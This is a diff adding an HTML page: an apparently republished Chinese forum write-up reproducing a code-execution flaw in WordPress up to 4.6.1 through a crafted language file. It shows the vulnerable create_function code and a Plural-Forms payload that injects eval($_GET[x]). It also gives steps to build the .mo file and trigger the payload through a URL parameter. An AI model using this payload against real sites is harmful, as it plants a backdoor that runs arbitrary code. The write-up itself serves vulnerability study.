@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Wordpress&lt;=4.6.1代码执行漏洞复现过程</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Wordpress&lt;=4.6.1代码执行漏洞复现过程</h1>
+
+<div class="meta">
+
+作者：AdminTony
+
+<br>
+
+发布时间：2016-10-29 23:01:30
+
+<br>
+
+浏览：2849
+
+&nbsp;&nbsp;
+
+评论：13
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Wordpress&lt;=4.6.1代码执行漏洞复现过程</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-10-29 23:01:30</span>
+<span class="meta_comments"><a href="articles-36509.html#comments">13</a></span>
+                        <span class="meta_author"><a href="members-profile-7752.html" title="AdminTony" rel="author" class="article-meta-data"><i class="fa fa-user"></i>AdminTony</a></span>
+                        <span class="meta_eyes">2849</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font size="3"></font><strong><font size="5">漏洞介绍：</font></strong><br>
+如果网站使用攻击者提前构造好的语言文件对网站、主题、插件来进行翻译的话，就可以执行任意代码。<br>
+<br>
+<strong><font size="5">利用条件：</font></strong><br>
+1.攻击者可以将自己构造的语言文件上传到网站服务器<br>
+<br>
+2.网站使用攻击者构造的语音文件来对主题、插件进行翻译<br>
+<br>
+<strong><font size="5">影响版本：</font></strong><br>
+&lt;=4.6.1 目前所有版本<br>
+<strong><font size="5">复现过程：</font></strong><br>
+<strong><font size="3">1&gt;漏洞产生原理：</font></strong><br>
+wp-includes\pomo\translations.php文件中，第203-209行：<div id="code0"><pre><code class="php">function make_plural_form_function($nplurals, $expression) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $expression = str_replace('n', '$n', $expression);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $func_body = "<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; \$index = (int)($expression);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return (\$index &lt; $nplurals)? \$index : $nplurals - 1;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return create_function('$n', $func_body);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }</code></pre></div>这里出现漏洞的是creat_function这个函数，来看下官方对这个函数的解释：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1610/1610292253bbdcfbb696976ac0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1610/1610292253bbdcfbb696976ac0.png" class="size-full visible animated" width="480px"></a></div><br>
+这个函数用eval来执行$code参数的内容，那么我们只要控制了$code这个参数传递来的内容就可以让任意代码被执行了。<br>
+<br>
+这里$code是怎么被eval执行的呢？<br>
+<br>
+那么就要先看一下create_function这个函数的实现过程了：<br>
+<br>
+1.获取参数($args)，函数体($code)<br>
+<br>
+2.拼凑一个"function_lambda_func($args){$code;}"的字符串<br>
+<br>
+3.eval这个字符串<br>
+<br>
+4.通过__lamdba_func在函数表中找到eval后获得的函数体，找不到会报错<br>
+<br>
+5.定义一个函数名："\000_lambda_".count(anoymous_functions)++;<br>
+<br>
+6.用新的函数名替代_lamdba_func；<br>
+<br>
+7.返回新的函数<br>
+<br>
+根据注释可以知道产生漏洞的这段代码创建的函数make_plural_form_function这个函数的作用是根据语言文件的plural forms这个header来创建函数并返回，plural forms中的$nplurals就是函数中的$nplurals,plural forms中的$plural就是函数中的$expression，那么控制语言文件的plural forms中的$plural即可控制$expression，因为$expression是$func_body的主要组成，所以控制了$expression就相当于控制了create_function函数的$code参数。<br>
+<br>
+看下正常的语言文件(wp-content\languages\zh_CN.po)：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1610/161029225544b636986d104a40.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1610/161029225544b636986d104a40.png" class="size-full visible animated" width="480px"></a></div><br>
+这里我们将plural修改一下，改为：<div id="code1"><pre><code>"Plural-Forms: nplurals=1; plural=n);}eval($_GET[x]);/*"</code></pre></div>简单解释一下这个payload(结合上面create_function函数实现步骤理解):<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1610/1610292256881967c09b830f69.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1610/1610292256881967c09b830f69.png" class="size-full visible animated" width="480px"></a></div><br>
+首先呢，)将$n前面那个(闭合，然后;结束$index = (int)($n)这个语句，然后}闭合函数体，然后/*将后面的字符注释掉，那么字符串就变成了：<br>
+<br>
+一个函数和eval($_GET[x]);这个语句。<br>
+<br>
+这样再执行第三步eval,就会把eval($_GET[x]);执行了，因此并不用调用创建的函数，这个代码就被执行了。<br>
+<strong><font size="3">2&gt;利用过程</font>：</strong><br>
+构造漏洞文件(wp-content\languages\zh_CN.po)：用notepad++打开，修改第九行为：<div id="code2"><pre><code>"Plural-Forms: nplurals=1; plural=n);}eval($_GET[x]);/*"</code></pre></div>然后保存，再用poedit打开修改后的.po文件<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1610/161029230065db055073c78de5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1610/161029230065db055073c78de5.png" class="size-full visible animated" width="480px"></a></div><br>
+点击保存，即可修改.mo文件(.mo文件算是.po文件的编译结果，而系统调用语言文件也是调用的.mo文件)<br>
+<br>
+保存的时候会报错，点确定就好。<br>
+<br>
+然后验证漏洞，打开主页，在url后面添加?x=phpinfo();即可显示phpinfo结果：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1610/1610292300dbaf8e986a29a443.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1610/1610292300dbaf8e986a29a443.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+参考文献：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.tuicool.com%2Farticles%2F2En2YfJ" target="_blank">http://www.tuicool.com/articles/2En2YfJ</a><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ichunqiu.com%2Fvm%2F56013%2F1" target="_blank">http://www.ichunqiu.com/vm/56013/1</a><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.2cto.com%2Farticle%2F201212%2F177146.html" target="_blank">http://www.2cto.com/article/201212/177146.html</a><br>
+<br>
+TCV = 0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/77/52_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7752.html"><span>AdminTony</span></a><span class="posts">65篇文章</span><span class="posts">1095篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
